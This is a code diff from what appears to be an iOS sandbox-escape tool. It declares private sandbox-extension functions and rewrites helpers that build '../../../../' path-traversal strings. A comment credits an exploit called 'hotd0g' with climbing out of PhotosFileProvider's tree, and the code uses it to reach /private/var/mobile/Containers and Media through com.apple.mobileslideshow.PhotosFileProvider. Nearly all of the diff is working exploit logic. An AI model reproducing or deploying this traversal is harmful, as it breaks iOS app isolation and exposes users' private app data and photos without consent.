@@ -21,8 +21,7 @@ extern int64_t sandbox_extension_consume(const char *token);
 extern char *sandbox_extension_issue_file(const char *extension_class,
                                           const char *path, uint32_t flags);
 
-NSString *const HBRootMobile = @"/private/var/mobile";
-NSString *const HBRootAppContainers = @"/private/var/mobile/Containers/Data/Application";
+NSString *const HBRootContainers = @"/private/var/mobile/Containers";
 NSString *const HBRootMedia = @"/private/var/mobile/Media";
 NSString *const HBRootLibrary = @"/private/var/mobile/Library";
 
@@ -98,7 +97,7 @@ static const NSTimeInterval kHBAutoResolveTimeout = 2.5;
 }
 
 + (NSArray<NSString *> *)seedRoots {
-    return @[ HBRootAppContainers, HBRootMedia, HBRootLibrary ];
+    return @[ HBRootContainers, HBRootMedia, HBRootLibrary ];
 }
 
 /// Everything under /private/var/mobile that exists. Only meaningful after at
@@ -417,34 +416,24 @@ static NSString *HBRelativePathForTarget(NSString *target) {
 }
 
 /// Traversal depths worth trying for a target, deepest first.
-static NSArray<NSString *> *HBRelativeCandidatesForTarget(NSString *target) {
-    NSString *mobile = @"/private/var/mobile";
-    if (![target hasPrefix:[mobile stringByAppendingString:@"/"]]) return @[];
+static NSArray<NSString *> *HBItemsForTarget(NSString *target) {
+    NSString *media = @"/private/var/mobile/Media";
+    NSString *containers = @"/private/var/mobile/Containers";
 
-    NSString *suffix = [target substringFromIndex:mobile.length + 1];
-    BOOL containers = [suffix isEqualToString:@"Containers"] || [suffix hasPrefix:@"Containers/"];
-
-    // The provider normalises "..", so several depths can reach the same place.
-    // Library only answers from the shallow end, Containers from the deep end,
-    // so try a spread instead of one guessed number.
-    NSArray<NSNumber *> *depths;
-    if (containers) {
-        depths = @[@4, @5, @6, @3, @2];
-    } else if ([suffix isEqualToString:@"Library"]) {
-        depths = @[@2, @3, @1, @4, @5, @6];
-    } else {
-        depths = @[@5, @6, @4, @7, @3, @2];
+    // hotd0g climbs out of PhotosFileProvider's own tree: four levels land on
+    // /private/var/mobile, so Containers is reached with "../../../../" and Media
+    // with "../../../../../Media".
+    if ([target isEqualToString:containers]) return @[@"../../../../"];
+    if ([target hasPrefix:[containers stringByAppendingString:@"/"]]) {
+        return @[[@"../../../../" stringByAppendingString:
+                  [target substringFromIndex:containers.length + 1]]];
     }
-
-    NSMutableArray<NSString *> *out = [NSMutableArray array];
-    for (NSNumber *depthNumber in depths) {
-        NSInteger depth = depthNumber.integerValue;
-        if (depth < 1) continue;
-        NSMutableString *dots = [NSMutableString string];
-        for (NSInteger i = 0; i < depth; i++) [dots appendString:@"../"];
-        [out addObject:[dots stringByAppendingString:suffix]];
+    if ([target isEqualToString:media]) return @[@"../../../../../Media"];
+    if ([target hasPrefix:[media stringByAppendingString:@"/"]]) {
+        return @[[@"../../../../../Media" stringByAppendingString:
+                  [target substringFromIndex:media.length]]];
     }
-    return out;
+    return @[];
 }
 
 static NSString *HBNormalizePath(NSString *path) {
@@ -525,9 +514,8 @@ static NSString *HBNormalizePath(NSString *path) {
             [self appendLog:[NSString stringWithFormat:@"%@ stat 失败，跳过 fid 方式", target]];
         }
 
-        for (NSString *relative in HBRelativeCandidatesForTarget(target)) {
-            [candidates addObject:@[@"com.apple.mobileslideshow.PhotosFileProvider", relative]];
-            [candidates addObject:@[@"com.apple.FileProvider.LocalStorage", relative]];
+        for (NSString *item in HBItemsForTarget(target)) {
+            [candidates addObject:@[@"com.apple.mobileslideshow.PhotosFileProvider", item]];
         }
 
         NSString *lastFailure = @"resolve 失败";
